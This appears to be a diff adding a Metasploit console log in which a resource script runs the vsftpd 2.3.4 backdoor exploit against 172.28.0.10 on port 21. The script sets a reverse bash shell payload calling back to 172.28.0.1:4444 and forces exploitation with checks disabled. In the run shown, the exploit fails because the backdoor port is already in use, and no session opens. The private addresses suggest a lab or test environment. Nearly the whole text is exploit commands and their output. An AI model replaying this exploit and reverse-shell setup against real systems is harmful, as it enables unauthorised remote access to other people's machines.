@@ -1,0 +1,38 @@
+[1m[34m[*][0m Processing scripts/msf_vsftpd2.rc for ERB directives.
+resource (scripts/msf_vsftpd2.rc)> use exploit/unix/ftp/vsftpd_234_backdoor
+[0m[1m[34m[*][0m Using configured payload cmd/linux/http/x86/meterpreter_reverse_tcp
+resource (scripts/msf_vsftpd2.rc)> set RHOSTS 172.28.0.10
+[0mRHOSTS => 172.28.0.10
+resource (scripts/msf_vsftpd2.rc)> set RPORT 21
+[0mRPORT => 21
+resource (scripts/msf_vsftpd2.rc)> set PAYLOAD cmd/unix/reverse_bash
+[0mPAYLOAD => cmd/unix/reverse_bash
+resource (scripts/msf_vsftpd2.rc)> set LHOST 172.28.0.1
+[0mLHOST => 172.28.0.1
+resource (scripts/msf_vsftpd2.rc)> set LPORT 4444
+[0mLPORT => 4444
+resource (scripts/msf_vsftpd2.rc)> set AutoCheck false
+[0mAutoCheck => false
+resource (scripts/msf_vsftpd2.rc)> set ForceExploit true
+[0mForceExploit => true
+resource (scripts/msf_vsftpd2.rc)> set ExitOnSession false
+[0m[1m[33m[!][0m Unknown datastore option: ExitOnSession.
+ExitOnSession => false
+resource (scripts/msf_vsftpd2.rc)> exploit -j
+[0m[1m[34m[*][0m Exploit running as background job 0.
+[1m[34m[*][0m Exploit completed, but no session was created.
+resource (scripts/msf_vsftpd2.rc)> sleep 20
+[0m[1m[34m[*][0m Started reverse TCP handler on 172.28.0.1:4444 
+[1m[33m[!][0m 172.28.0.10:21 - AutoCheck is disabled, proceeding with exploitation
+[1m[33m[!][0m 172.28.0.10:21 - The port used by the backdoor bind listener is already open. Trying...
+[1m[31m[-][0m 172.28.0.10:21 - The service on port 6200/TCP does not appear to be a fresh shell. Already exploited?
+[1m[31m[-][0m 172.28.0.10:21 - Exploit aborted due to failure: none: Backdoor already in-use
+resource (scripts/msf_vsftpd2.rc)> sessions -l
+[0m
+Active sessions
+===============
+
+No active sessions.
+
+resource (scripts/msf_vsftpd2.rc)> exit
+[0m
